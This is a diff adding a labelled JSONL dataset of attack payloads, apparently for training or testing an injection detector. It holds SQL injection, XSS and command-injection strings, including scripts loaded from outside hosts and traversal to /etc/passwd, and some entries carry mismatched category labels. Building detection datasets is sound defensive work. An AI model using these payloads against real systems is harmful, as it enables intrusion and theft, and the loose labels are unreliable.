@@ -1,0 +1,485 @@
+{"label": "attack", "category": "sqli", "payload": " and 1=( if((load_file(char(110,46,101,120,11 ..."}
+{"label": "attack", "category": "sqli", "payload": " or (EXISTS)"}
+{"label": "attack", "category": "sqli", "payload": " or 1/*"}
+{"label": "attack", "category": "sqli", "payload": " or 2 > 1"}
+{"label": "attack", "category": "sqli", "payload": " or 2 between 1 and 3"}
+{"label": "attack", "category": "sqli", "payload": " or a = a"}
+{"label": "attack", "category": "sqli", "payload": " or a=a"}
+{"label": "attack", "category": "sqli", "payload": " or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": " or sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "!"}
+{"label": "attack", "category": "sqli", "payload": "\" \""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"\" \""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"\"&\""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"\"*\""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"\"-\""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"\"^\""}
+{"label": "attack", "category": "sqli", "payload": "\" or \"a\"=\"a"}
+{"label": "attack", "category": "sqli", "payload": "\" or \"x\"=\"x"}
+{"label": "attack", "category": "sqli", "payload": "\" or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "\" or isNULL(1/0) /*"}
+{"label": "attack", "category": "sqli", "payload": "\" or sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "\" or sleep(__TIME__)=\""}
+{"label": "attack", "category": "sqli", "payload": "\"&\""}
+{"label": "attack", "category": "sqli", "payload": "\") or (\"x\")=(\"x"}
+{"label": "attack", "category": "sqli", "payload": "\") or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "\") or sleep(__TIME__)=\""}
+{"label": "attack", "category": "sqli", "payload": "\")) or ((\"x\"))=((\"x"}
+{"label": "attack", "category": "sqli", "payload": "\")) or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "\")) or sleep(__TIME__)=\""}
+{"label": "attack", "category": "sqli", "payload": "\"*\""}
+{"label": "attack", "category": "sqli", "payload": "\"-\""}
+{"label": "attack", "category": "sqli", "payload": "\"^\""}
+{"label": "attack", "category": "sqli", "payload": "\"hi\"\") or (\"\"a\"\"=\"\"a\""}
+{"label": "attack", "category": "sqli", "payload": "%20$(sleep%2050)"}
+{"label": "attack", "category": "sqli", "payload": "%20or%201=1"}
+{"label": "attack", "category": "sqli", "payload": "%20or%20x=x"}
+{"label": "attack", "category": "sqli", "payload": "%21"}
+{"label": "attack", "category": "sqli", "payload": "%26"}
+{"label": "attack", "category": "sqli", "payload": "%27%20or%201=1"}
+{"label": "attack", "category": "sqli", "payload": "%28"}
+{"label": "attack", "category": "sqli", "payload": "%29"}
+{"label": "attack", "category": "sqli", "payload": "%2A%28%7C%28mail%3D%2A%29%29"}
+{"label": "attack", "category": "sqli", "payload": "%2A%28%7C%28objectclass%3D%2A%29%29"}
+{"label": "attack", "category": "sqli", "payload": "%2A%7C"}
+{"label": "attack", "category": "sqli", "payload": "%7C"}
+{"label": "attack", "category": "sqli", "payload": "%C0%80%27%C0%80%C0%80%C0%80O%C0%82R%C0%80%C0%801%C0%80%C0%A11"}
+{"label": "attack", "category": "sqli", "payload": "&"}
+{"label": "attack", "category": "sqli", "payload": "("}
+{"label": "attack", "category": "sqli", "payload": "(sqlattempt2)"}
+{"label": "attack", "category": "sqli", "payload": "(sqlvuln)"}
+{"label": "attack", "category": "sqli", "payload": "(||6)"}
+{"label": "attack", "category": "sqli", "payload": ")"}
+{"label": "attack", "category": "sqli", "payload": ") or (a=a"}
+{"label": "attack", "category": "sqli", "payload": ") or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": ")) or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "*(|(mail=*))"}
+{"label": "attack", "category": "sqli", "payload": "*(|(objectclass=*))"}
+{"label": "attack", "category": "sqli", "payload": "*/*"}
+{"label": "attack", "category": "sqli", "payload": "*|"}
+{"label": "attack", "category": "sqli", "payload": "+sqlvuln"}
+{"label": "attack", "category": "sqli", "payload": ",@variable"}
+{"label": "attack", "category": "sqli", "payload": "/"}
+{"label": "attack", "category": "sqli", "payload": "/**/or/**/1/**/=/**/1"}
+{"label": "attack", "category": "sqli", "payload": "//"}
+{"label": "attack", "category": "sqli", "payload": "//*"}
+{"label": "attack", "category": "sqli", "payload": "0"}
+{"label": "attack", "category": "sqli", "payload": "0x730065006c0065006300740020004000400076006500 ..."}
+{"label": "attack", "category": "sqli", "payload": "0x770061006900740066006F0072002000640065006C00 ..."}
+{"label": "attack", "category": "sqli", "payload": "0x77616974666F722064656C61792027303A303A313027 ..."}
+{"label": "attack", "category": "sqli", "payload": "1 and 1=1"}
+{"label": "attack", "category": "sqli", "payload": "1 or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "1 or sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "1) or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "1) or sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "1)) or benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "1)) or sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "21 %"}
+{"label": "attack", "category": "sqli", "payload": "26 %"}
+{"label": "attack", "category": "sqli", "payload": "28 %"}
+{"label": "attack", "category": "sqli", "payload": "29 %"}
+{"label": "attack", "category": "sqli", "payload": "3.10E+17"}
+{"label": "attack", "category": "sqli", "payload": "?"}
+{"label": "attack", "category": "sqli", "payload": "@variable"}
+{"label": "attack", "category": "sqli", "payload": "PRINT"}
+{"label": "attack", "category": "sqli", "payload": "PRINT @@variable"}
+{"label": "attack", "category": "sqli", "payload": "\\x27UNION SELECT"}
+{"label": "attack", "category": "sqli", "payload": "admin\" #"}
+{"label": "attack", "category": "sqli", "payload": "admin\" or \"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "admin\" or \"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "admin\" or \"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or \"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or \"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or \"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or (\"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or (\"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "admin\") or (\"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "admin\"/*"}
+{"label": "attack", "category": "sqli", "payload": "as"}
+{"label": "attack", "category": "sqli", "payload": "asc"}
+{"label": "attack", "category": "sqli", "payload": "benchmark(10000000,MD5(1))#"}
+{"label": "attack", "category": "sqli", "payload": "bfilename"}
+{"label": "attack", "category": "sqli", "payload": "char%4039%41%2b%40SELECT"}
+{"label": "attack", "category": "sqli", "payload": "declare @q nvarchar (200) 0x730065006c00650063 ..."}
+{"label": "attack", "category": "sqli", "payload": "delete"}
+{"label": "attack", "category": "sqli", "payload": "desc"}
+{"label": "attack", "category": "sqli", "payload": "distinct"}
+{"label": "attack", "category": "sqli", "payload": "handler"}
+{"label": "attack", "category": "sqli", "payload": "having"}
+{"label": "attack", "category": "sqli", "payload": "hi or a=a"}
+{"label": "attack", "category": "sqli", "payload": "insert"}
+{"label": "attack", "category": "sqli", "payload": "like"}
+{"label": "attack", "category": "sqli", "payload": "limit"}
+{"label": "attack", "category": "sqli", "payload": "or"}
+{"label": "attack", "category": "sqli", "payload": "or a = a"}
+{"label": "attack", "category": "sqli", "payload": "or a=a"}
+{"label": "attack", "category": "sqli", "payload": "or isNULL(1/0) /*"}
+{"label": "attack", "category": "sqli", "payload": "or%201=1"}
+{"label": "attack", "category": "sqli", "payload": "order by"}
+{"label": "attack", "category": "sqli", "payload": "procedure"}
+{"label": "attack", "category": "sqli", "payload": "replace"}
+{"label": "attack", "category": "sqli", "payload": "root\" #"}
+{"label": "attack", "category": "sqli", "payload": "root\" or \"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "root\" or \"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "root\" or \"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "root\") or \"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "root\") or \"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "root\") or \"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "root\") or (\"1\"=\"1"}
+{"label": "attack", "category": "sqli", "payload": "root\") or (\"1\"=\"1\"#"}
+{"label": "attack", "category": "sqli", "payload": "root\") or (\"1\"=\"1\"/*"}
+{"label": "attack", "category": "sqli", "payload": "root\"/*"}
+{"label": "attack", "category": "sqli", "payload": "select"}
+{"label": "attack", "category": "sqli", "payload": "sleep(__TIME__)#"}
+{"label": "attack", "category": "sqli", "payload": "sqlvuln"}
+{"label": "attack", "category": "sqli", "payload": "to_timestamp_tz"}
+{"label": "attack", "category": "sqli", "payload": "truncate"}
+{"label": "attack", "category": "sqli", "payload": "tz_offset"}
+{"label": "attack", "category": "sqli", "payload": "uni/**/on sel/**/ect"}
+{"label": "attack", "category": "sqli", "payload": "update"}
+{"label": "attack", "category": "sqli", "payload": "|"}
+{"label": "attack", "category": "sqli", "payload": "||(elt(-3+5,bin(15),ord(10),hex(char(45))))"}
+{"label": "attack", "category": "sqli", "payload": "||6"}
+{"label": "attack", "category": "sqli", "payload": "||UTL_HTTP.REQUEST"}
+{"label": "attack", "category": "sqli", "payload": "’ or ‘1’=’1"}
+{"label": "attack", "category": "xss", "payload": " <OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://ha.ckers.org/scriptlet.html\"></OBJECT>"}
+{"label": "attack", "category": "xss", "payload": "\"-prompt(8)-\""}
+{"label": "attack", "category": "xss", "payload": "%3C"}
+{"label": "attack", "category": "xss", "payload": "&#0000060"}
+{"label": "attack", "category": "xss", "payload": "&#000060"}
+{"label": "attack", "category": "xss", "payload": "&#00060"}
+{"label": "attack", "category": "xss", "payload": "&#0060"}
+{"label": "attack", "category": "xss", "payload": "&#060"}
+{"label": "attack", "category": "xss", "payload": "&#60"}
+{"label": "attack", "category": "xss", "payload": "&#X000003C"}
+{"label": "attack", "category": "xss", "payload": "&#X000003c"}
+{"label": "attack", "category": "xss", "payload": "&#X00003C"}
+{"label": "attack", "category": "xss", "payload": "&#X00003c"}
+{"label": "attack", "category": "xss", "payload": "&#X0003C"}
+{"label": "attack", "category": "xss", "payload": "&#X0003c"}
+{"label": "attack", "category": "xss", "payload": "&#X003C"}
+{"label": "attack", "category": "xss", "payload": "&#X003c"}
+{"label": "attack", "category": "xss", "payload": "&#X03C"}
+{"label": "attack", "category": "xss", "payload": "&#X03c"}
+{"label": "attack", "category": "xss", "payload": "&#X3C"}
+{"label": "attack", "category": "xss", "payload": "&#X3c"}
+{"label": "attack", "category": "xss", "payload": "&#x000003C"}
+{"label": "attack", "category": "xss", "payload": "&#x000003c"}
+{"label": "attack", "category": "xss", "payload": "&#x00003C"}
+{"label": "attack", "category": "xss", "payload": "&#x00003c"}
+{"label": "attack", "category": "xss", "payload": "&#x0003C"}
+{"label": "attack", "category": "xss", "payload": "&#x0003c"}
+{"label": "attack", "category": "xss", "payload": "&#x003C"}
+{"label": "attack", "category": "xss", "payload": "&#x003c"}
+{"label": "attack", "category": "xss", "payload": "&#x03C"}
+{"label": "attack", "category": "xss", "payload": "&#x03c"}
+{"label": "attack", "category": "xss", "payload": "&#x3C"}
+{"label": "attack", "category": "xss", "payload": "&#x3c"}
+{"label": "attack", "category": "xss", "payload": "&LT"}
+{"label": "attack", "category": "xss", "payload": "&lt"}
+{"label": "attack", "category": "xss", "payload": "</body>"}
+{"label": "attack", "category": "xss", "payload": "</html>"}
+{"label": "attack", "category": "xss", "payload": "<<scr\\0ipt/src=http://xss.com/xss.js></script"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"htt\tp://6\t6.000146.0x7.147/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"htt p://6 6.000146.0x7.147/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"http://0102.0146.0007.00000223/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"http://0x42.0x0000066.0x7.0x93/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"http://1113982867/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<A HREF=\"http://66.102.7.147/\">XSS</A>"}
+{"label": "attack", "category": "xss", "payload": "<EMBED SRC=\"http://ha.ckers.org/xss.swf\" AllowScriptAccess=\"always\"></EMBED>"}
+{"label": "attack", "category": "xss", "payload": "<EMBED SRC=\"http://hacker.com/xss.swf\" AllowScriptAccess=\"always\">"}
+{"label": "attack", "category": "xss", "payload": "<HTML xmlns:xss><?import namespace=\"xss\" implementation=\"http://www.securitycompass.com/xss.htc\"><xss:xss>XSS</xss:xss></html>"}
+{"label": "attack", "category": "xss", "payload": "<HTML><BODY>"}
+{"label": "attack", "category": "xss", "payload": "<LAYER SRC=\"%(scriptlet)s\"></LAYER>"}
+{"label": "attack", "category": "xss", "payload": "<LAYER SRC=\"http://ha.ckers.org/scriptlet.html\"></LAYER>"}
+{"label": "attack", "category": "xss", "payload": "<LINK REL=\"stylesheet\" HREF=\"http://ha.ckers.org/xss.css\">"}
+{"label": "attack", "category": "xss", "payload": "<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"%(scriptlet)s\"></OBJECT>"}
+{"label": "attack", "category": "xss", "payload": "<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://ha.ckers.org/scriptlet.html\"></OBJECT>"}
+{"label": "attack", "category": "xss", "payload": "<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://hacker.com/xss.html\">"}
+{"label": "attack", "category": "xss", "payload": "<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://www.securitycompass.com/scriptlet.html\"></object>"}
+{"label": "attack", "category": "xss", "payload": "<STYLE>BODY{-moz-binding:url(\"http://ha.ckers.org/xssmoz.xml#xss\")}</STYLE>"}
+{"label": "attack", "category": "xss", "payload": "<XML SRC=\"http://ha.ckers.org/xsstest.xml\" ID=I></XML>"}
+{"label": "attack", "category": "xss", "payload": "<div datafld=\"b\" dataformatas=\"html\" datasrc=\"#X\"></div>"}
+{"label": "attack", "category": "xss", "payload": "<div style=content:url(%(svg)s)></div>"}
+{"label": "attack", "category": "xss", "payload": "<div/style=\"width:expression(confirm(1))\">X</div> {IE7}"}
+{"label": "attack", "category": "xss", "payload": "<embed code=\"http://businessinfo.co.uk/labs/xss/xss.swf\" allowscriptaccess=always>"}
+{"label": "attack", "category": "xss", "payload": "<embed code=\"http://businessinfo.co.uk/labs/xss/xss.swf\" allowscriptaccess=always>?"}
+{"label": "attack", "category": "xss", "payload": "<embed code=%(scriptlet)s></embed>"}
+{"label": "attack", "category": "xss", "payload": "<embed src=\"http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf\">"}
+{"label": "attack", "category": "xss", "payload": "<embed src=\"http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf\"> ?"}
+{"label": "attack", "category": "xss", "payload": "<embed src=%(jscript)s></embed>"}
+{"label": "attack", "category": "xss", "payload": "<embed type=\"image\" src=%(scriptlet)s></embed>"}
+{"label": "attack", "category": "xss", "payload": "<h1><font color=blue>hellox worldss</h1>"}
+{"label": "attack", "category": "xss", "payload": "<math><a xlink:href=\"//jsfiddle.net/t846h/\">click"}
+{"label": "attack", "category": "xss", "payload": "<meta charset=\"x-imap4-modified-utf7\">&ADz&AGn&AG0&AEf&ACA&AHM&AHI&AGO&AD0&AGn&ACA&AG8Abg&AGUAcgByAG8AcgA9AGEAbABlAHIAdAAoADEAKQ&ACAAPABi"}
+{"label": "attack", "category": "xss", "payload": "<object data=\"http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf\">"}
+{"label": "attack", "category": "xss", "payload": "<object data=\"http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf\">?"}
+{"label": "attack", "category": "xss", "payload": "<object type=\"text/x-scriptlet\" data=\"http://jsfiddle.net/XLE63/ \"></object>"}
+{"label": "attack", "category": "xss", "payload": "<style>BODY{-moz-binding:url(\"http://www.securitycompass.com/xssmoz.xml#xss\")}</style>"}
+{"label": "attack", "category": "xss", "payload": "<x style=\"behavior:url(%(sct)s)\">"}
+{"label": "attack", "category": "xss", "payload": "<xml id=\"xss\" src=\"%(htc)s\"></xml> <label dataformatas=\"html\" datasrc=\"#xss\" datafld=\"payload\"></label>"}
+{"label": "attack", "category": "xss", "payload": "Execute(MsgBox(chr(88)&chr(83)&chr(83)))<"}
+{"label": "attack", "category": "xss", "payload": "Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser"}
+{"label": "attack", "category": "xss", "payload": "\\u003C"}
+{"label": "attack", "category": "xss", "payload": "\\u003c"}
+{"label": "attack", "category": "xss", "payload": "\\x3C"}
+{"label": "attack", "category": "xss", "payload": "\\x3c"}
+{"label": "attack", "category": "xss", "payload": "http://www.simpatie.ro/index.php?page=top_movies&cat=13&p=2 p=2 ??XSS??"}
+{"label": "attack", "category": "xss", "payload": "src=\"http://www.site.com/XSS.js\"></script>"}
+{"label": "attack", "category": "rce", "payload": "&echo EDOOGB$((28+29))$(echo EDOOGB)EDOOGB//"}
+{"label": "attack", "category": "rce", "payload": "\"&echo QDNJWL$((73+61))$(echo QDNJWL)QDNJWL|"}
+{"label": "attack", "category": "rce", "payload": "|echo RGHPOG$((64+34))$(echo RGHPOG)RGHPOG|"}
+{"label": "attack", "category": "rce", "payload": "&echo OSUMBG$((2+75))$(echo OSUMBG)OSUMBG\\\\"}
+{"label": "attack", "category": "rce", "payload": "*(|(objectclass=*))"}
+{"label": "attack", "category": "rce", "payload": "&&echo ZHQBQS$((72+22))$(echo ZHQBQS)ZHQBQS//"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSEMHHKB$((6+28))$(echo$IFSEMHHKB)EMHHKB"}
+{"label": "attack", "category": "rce", "payload": "\"|echo JFFFCK$((98+39))$(echo JFFFCK)JFFFCK"}
+{"label": "attack", "category": "rce", "payload": ")print(`echo GGCMZV`.`echo $((6+53))`.`echo GGCMZV`.`echo GGCMZV`))}GGCMZV"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo FRTWQZ$((70+78))$(echo FRTWQZ)FRTWQZ//"}
+{"label": "attack", "category": "rce", "payload": "\" echo VXREMW$((56+44))$(echo VXREMW)VXREMW\\"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSTCNIRU$((23+88))$(echo$IFSTCNIRU)TCNIRU|"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo KXEBPS$((55+92))$(echo KXEBPS)KXEBPS//"}
+{"label": "attack", "category": "rce", "payload": "+"}
+{"label": "attack", "category": "rce", "payload": "&echo NWMZCF$((57+72))$(echo NWMZCF)NWMZCF"}
+{"label": "attack", "category": "rce", "payload": "echo UUKZPI$((71+35))$(echo UUKZPI)UUKZPI//"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSWYWPXY$((38+95))$(echo$IFSWYWPXY)WYWPXY//"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSPDNJNK$((22+74))$(echo$IFSPDNJNK)PDNJNK\""}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSITMNHS$((43+23))$(echo$IFSITMNHS)ITMNHS&"}
+{"label": "attack", "category": "rce", "payload": "\"\necho$IFSVFVGSF$((75+11))$(echo$IFSVFVGSF)VFVGSF\""}
+{"label": "attack", "category": "rce", "payload": "%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d%d"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSAHYRFK$((59+15))$(echo$IFSAHYRFK)AHYRFK\""}
+{"label": "attack", "category": "rce", "payload": "&&echo TETKKY$((84+73))$(echo TETKKY)TETKKY|"}
+{"label": "attack", "category": "rce", "payload": "\"&echo$IFSUTHIQI$((14+78))$(echo$IFSUTHIQI)UTHIQI"}
+{"label": "attack", "category": "rce", "payload": " echo AGJORR$((30+64))$(echo AGJORR)AGJORR//"}
+{"label": "attack", "category": "rce", "payload": "\"\necho JLXCCQ$((76+40))$(echo JLXCCQ)JLXCCQ|"}
+{"label": "attack", "category": "rce", "payload": "2"}
+{"label": "attack", "category": "rce", "payload": "../../../../../../../../../../../../etc/passwd"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSGJJLJU$((79+31))$(echo$IFSGJJLJU)GJJLJU\\\\"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSKQIOUW$((81+20))$(echo$IFSKQIOUW)KQIOUW|"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSGEDMFF$((95+24))$(echo$IFSGEDMFF)GEDMFF"}
+{"label": "attack", "category": "rce", "payload": "echo WHLWIO$((67+20))$(echo WHLWIO)WHLWIO\\\\"}
+{"label": "attack", "category": "rce", "payload": "&&echo VYNOHQ$((96+30))$(echo VYNOHQ)VYNOHQ"}
+{"label": "attack", "category": "rce", "payload": "|echo DMMNWK$((14+86))$(echo DMMNWK)DMMNWK"}
+{"label": "attack", "category": "rce", "payload": "|echo WKXARD$((95+10))$(echo WKXARD)WKXARD"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSKDHDGC$((60+80))$(echo$IFSKDHDGC)KDHDGC\\"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo FNCMMT$((70+94))$(echo FNCMMT)FNCMMT|"}
+{"label": "attack", "category": "rce", "payload": "\"&echo GVQEOC$((57+36))$(echo GVQEOC)GVQEOC\""}
+{"label": "attack", "category": "rce", "payload": "\" echo TZKEKG$((48+96))$(echo TZKEKG)TZKEKG|"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSTGFHRF$((49+19))$(echo$IFSTGFHRF)TGFHRF//"}
+{"label": "attack", "category": "rce", "payload": "\"|echo SAQMPN$((71+20))$(echo SAQMPN)SAQMPN|"}
+{"label": "attack", "category": "rce", "payload": "\"|echo$IFSMNAWIZ$((59+73))$(echo$IFSMNAWIZ)MNAWIZ\\"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSAOWKBV$((93+9))$(echo$IFSAOWKBV)AOWKBV|"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSCZXGHY$((46+9))$(echo$IFSCZXGHY)CZXGHY&"}
+{"label": "attack", "category": "rce", "payload": "|nid\\n"}
+{"label": "attack", "category": "rce", "payload": "echo KOGUZU$((35+4))$(echo KOGUZU)KOGUZU//"}
+{"label": "attack", "category": "rce", "payload": "\"\necho QBALEF$((39+26))$(echo QBALEF)QBALEF&"}
+{"label": "attack", "category": "rce", "payload": "\" echo GBJIVY$((45+22))$(echo GBJIVY)GBJIVY|"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSREQHRF$((82+40))$(echo$IFSREQHRF)REQHRF|"}
+{"label": "attack", "category": "rce", "payload": "\"||echo OMAHVH$((14+99))$(echo OMAHVH)OMAHVH\\\\"}
+{"label": "attack", "category": "rce", "payload": " echo XHVOFZ$((83+80))$(echo XHVOFZ)XHVOFZ//"}
+{"label": "attack", "category": "rce", "payload": "`"}
+{"label": "attack", "category": "rce", "payload": "&echo QLFUON$((35+62))$(echo QLFUON)QLFUON\""}
+{"label": "attack", "category": "rce", "payload": " echo LHYXBV$((13+29))$(echo LHYXBV)LHYXBV\\"}
+{"label": "attack", "category": "rce", "payload": "& ping -i 30 127.0.0.1 &"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSAZHTSE$((68+19))$(echo$IFSAZHTSE)AZHTSE\""}
+{"label": "attack", "category": "rce", "payload": "echo$IFSFMNKKS$((72+97))$(echo$IFSFMNKKS)FMNKKS\""}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSJQVAMD$((56+15))$(echo$IFSJQVAMD)JQVAMD\""}
+{"label": "attack", "category": "rce", "payload": " echo JMDNRV$((22+54))$(echo JMDNRV)JMDNRV\""}
+{"label": "attack", "category": "rce", "payload": "|echo KDOBDY$((28+82))$(echo KDOBDY)KDOBDY|"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSLYCEOO$((22+78))$(echo$IFSLYCEOO)LYCEOO|"}
+{"label": "attack", "category": "rce", "payload": "|echo XHGLDQ$((49+17))$(echo XHGLDQ)XHGLDQ"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo NMVRBB$((60+26))$(echo NMVRBB)NMVRBB//"}
+{"label": "attack", "category": "rce", "payload": "\" echo NNFNUJ$((32+42))$(echo NNFNUJ)NNFNUJ\\\\"}
+{"label": "attack", "category": "rce", "payload": "\" echo KCONLL$((35+55))$(echo KCONLL)KCONLL|"}
+{"label": "attack", "category": "rce", "payload": "\necho KEARQO$((52+94))$(echo KEARQO)KEARQO|"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo$IFSDQZQSK$((47+7))$(echo$IFSDQZQSK)DQZQSK|"}
+{"label": "attack", "category": "rce", "payload": "||echo OVDJWG$((12+73))$(echo OVDJWG)OVDJWG\""}
+{"label": "attack", "category": "rce", "payload": "&&echo NWPTID$((80+31))$(echo NWPTID)NWPTID"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSBMUAXQ$((31+95))$(echo$IFSBMUAXQ)BMUAXQ//"}
+{"label": "attack", "category": "rce", "payload": "\"||echo FFTCDY$((19+95))$(echo FFTCDY)FFTCDY&"}
+{"label": "attack", "category": "rce", "payload": "echo$IFSUYTATZ$((65+69))$(echo$IFSUYTATZ)UYTATZ"}
+{"label": "attack", "category": "rce", "payload": "insert"}
+{"label": "attack", "category": "rce", "payload": "%s%p%x%d"}
+{"label": "attack", "category": "rce", "payload": "|echo SUHDBU$((66+15))$(echo SUHDBU)SUHDBU"}
+{"label": "attack", "category": "rce", "payload": "\"||echo PLTNLH$((0+63))$(echo PLTNLH)PLTNLH//"}
+{"label": "attack", "category": "rce", "payload": "\" echo QIOHVO$((71+18))$(echo QIOHVO)QIOHVO"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSIREVYM$((76+29))$(echo$IFSIREVYM)IREVYM\""}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSGCTODU$((64+18))$(echo$IFSGCTODU)GCTODU|"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSXVVJRH$((4+71))$(echo$IFSXVVJRH)XVVJRH|"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSWMOQUS$((33+35))$(echo$IFSWMOQUS)WMOQUS\""}
+{"label": "attack", "category": "rce", "payload": "&echo YSZWVH$((93+51))$(echo YSZWVH)YSZWVH"}
+{"label": "attack", "category": "rce", "payload": "&&echo YFZXJX$((50+26))$(echo YFZXJX)YFZXJX//"}
+{"label": "attack", "category": "rce", "payload": "|echo RQGHQR$((90+57))$(echo RQGHQR)RQGHQR|"}
+{"label": "attack", "category": "rce", "payload": " echo MIJFWA$((64+47))$(echo MIJFWA)MIJFWA&"}
+{"label": "attack", "category": "rce", "payload": "&echo JVRRJE$((66+84))$(echo JVRRJE)JVRRJE//"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSIEMDKC$((84+27))$(echo$IFSIEMDKC)IEMDKC|"}
+{"label": "attack", "category": "rce", "payload": "\"||echo FFARMZ$((95+61))$(echo FFARMZ)FFARMZ|"}
+{"label": "attack", "category": "rce", "payload": "&&echo RBCZEH$((34+18))$(echo RBCZEH)RBCZEH\\"}
+{"label": "attack", "category": "rce", "payload": "<<<"}
+{"label": "attack", "category": "rce", "payload": "%0Aid%0A"}
+{"label": "attack", "category": "rce", "payload": "\"|echo$IFSGCRAHC$((53+91))$(echo$IFSGCRAHC)GCRAHC"}
+{"label": "attack", "category": "rce", "payload": "\necho UNXWMT$((40+95))$(echo UNXWMT)UNXWMT\""}
+{"label": "attack", "category": "rce", "payload": "\necho KYCGWH$((95+3))$(echo KYCGWH)KYCGWH"}
+{"label": "attack", "category": "rce", "payload": "/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"}
+{"label": "attack", "category": "rce", "payload": "\necho BLZAZS$((67+95))$(echo BLZAZS)BLZAZS\""}
+{"label": "attack", "category": "rce", "payload": "&echo QLUITC$((73+99))$(echo QLUITC)QLUITC//"}
+{"label": "attack", "category": "rce", "payload": "\" echo UUXKTB$((57+32))$(echo UUXKTB)UUXKTB"}
+{"label": "attack", "category": "rce", "payload": "&echo RKCZIL$((79+92))$(echo RKCZIL)RKCZIL\\"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSCYPEHE$((10+73))$(echo$IFSCYPEHE)CYPEHE&"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSWYLAHG$((98+68))$(echo$IFSWYLAHG)WYLAHG\\"}
